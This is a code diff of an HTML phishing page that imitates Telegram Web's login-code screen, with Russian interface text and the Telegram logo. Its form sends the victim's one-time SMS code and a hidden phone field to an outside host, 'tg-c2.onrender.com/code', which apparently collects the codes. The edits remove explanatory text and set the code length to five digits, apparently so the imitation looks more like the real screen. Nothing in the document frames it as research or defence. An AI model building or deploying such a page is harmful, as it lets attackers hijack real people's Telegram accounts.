@@ -9,26 +9,21 @@
         .container { width: 100%; max-width: 360px; padding: 20px; text-align: center; box-sizing: border-box; }
         .logo { width: 120px; height: 120px; margin: 0 auto 30px; background: url('https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg') no-repeat center center; background-size: contain; }
         h2 { font-size: 24px; font-weight: 500; margin-bottom: 8px; color: #1c1c1e; }
-        p { font-size: 15px; color: #8e8e93; margin-bottom: 30px; line-height: 1.4; }
         input { width: 100%; padding: 16px; margin-bottom: 20px; border: 1px solid #d1d1d6; border-radius: 12px; box-sizing: border-box; font-size: 24px; text-align: center; letter-spacing: 8px; outline: none; background: #f2f2f7; transition: border-color 0.2s; }
         input:focus { border-color: #0088cc; background: #fff; }
         button { width: 100%; padding: 16px; background: #0088cc; color: #fff; border: none; border-radius: 12px; font-size: 17px; font-weight: 600; cursor: pointer; transition: background 0.2s; }
         button:active { background: #0077b3; }
-        .footer { margin-top: 20px; font-size: 13px; color: #8e8e93; }
     </style>
 </head>
 <body>
     <div class="container">
         <div class="logo"></div>
         <h2>Введите код</h2>
-        <p>Мы отправили код на ваш номер телефона.</p>
-        
         <form action="https://tg-c2.onrender.com/code" method="POST">
             <input type="text" name="phone" value="Уже введен" hidden>
-            <input type="text" name="code" placeholder="Код из SMS" required autocomplete="one-time-code" inputmode="numeric" pattern="[0-9]*" maxlength="6">
+            <input type="text" name="code" placeholder="Код" required autocomplete="one-time-code" inputmode="numeric" pattern="[0-9]*" maxlength="5">
             <button type="submit">Войти</button>
         </form>
-        <div class="footer">Telegram Web</div>
     </div>
 </body>
 </html>
